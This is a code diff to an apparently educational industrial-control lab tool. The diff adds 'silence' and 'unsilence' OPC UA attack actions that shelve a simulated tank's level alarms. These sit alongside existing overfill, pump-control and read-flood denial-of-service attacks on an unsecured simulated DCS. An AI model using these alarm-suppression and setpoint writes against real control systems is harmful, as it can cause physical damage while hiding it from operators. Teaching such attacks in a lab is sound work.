@@ -6,6 +6,8 @@
     python "FAULT OR ATTACK.py" --opcua-attack overfill     raise the level setpoint to 98 %
     python "FAULT OR ATTACK.py" --opcua-attack reset-fill   put it back
     python "FAULT OR ATTACK.py" --opcua-attack flood        keep the DCS busy with read requests for 20 s (denial of service)
+    python "FAULT OR ATTACK.py" --opcua-attack silence      shelve the tank's level alarms (alarm suppression)
+    python "FAULT OR ATTACK.py" --opcua-attack unsilence    put them back in service
     add  --opcua opc.tcp://192.168.1.50:4840/fault-or-attack/  to attack the control laptop across your own Wi-Fi
 
 Why it works: the simulated DCS runs with no OPC UA security, like many installs in the field. OPC UA itself can
@@ -23,9 +25,9 @@ from urllib.parse import urlsplit
 from ..modbus.attacker import allowed_target
 from . import default_url, require
 from .security import CERT_DIR, CONSOLE, explain, secure_client
-from .tags import FILL_TAG, FORCE_TAG, NAMESPACE, PROCESS_TAGS
+from .tags import FILL_TAG, FORCE_TAG, NAMESPACE, PROCESS_TAGS, SHELVE_TAG
 
-ACTIONS = ("browse", "pump-on", "pump-off", "overfill", "reset-fill", "flood")
+ACTIONS = ("browse", "pump-on", "pump-off", "overfill", "reset-fill", "flood", "silence", "unsilence")
 FLOOD_WORKERS = 8          # requests kept in flight at once during a flood
 
 
@@ -92,11 +94,22 @@ async def _attack(action: str, url: str, level: float, say, user: str | None, pa
                 shown = dv.Value.Value if dv.StatusCode.is_good() and dv.Value is not None else "(bad quality)"
                 if isinstance(shown, float):
                     shown = f"{shown:.1f}"
-                say(f"  {tag:<18} {shown}" + ("   <- writable" if tag in (FORCE_TAG, FILL_TAG) else ""))
+                say(f"  {tag:<26} {shown}" + ("   <- writable" if tag in (FORCE_TAG, FILL_TAG, SHELVE_TAG) else ""))
             say("Every tag read anonymously: the DCS has no OPC UA security turned on." if not password else
                 "Reading works with the console account; writing will not (it is read-only).")
         elif action == "flood":
             await _flood(client, node(PROCESS_TAGS["sensor"][0]), seconds, say)
+        elif action in ("silence", "unsilence"):
+            on = action == "silence"
+            try:
+                await node(SHELVE_TAG).write_value(ua.DataValue(ua.Variant(on, ua.VariantType.Boolean)))
+            except Exception as e:
+                say(explain(e, writing=True))
+                return False
+            say(f"Wrote {SHELVE_TAG} = {on}. " + ("The tank's level alarms are shelved: the operator will not see a "
+                                                    "high level. Real attackers silence the alarms before they act. "
+                                                    "Watch the console." if on else
+                                                    "The level alarms are back in service."))
         elif action in ("pump-on", "pump-off"):
             on = action == "pump-on"
             try:
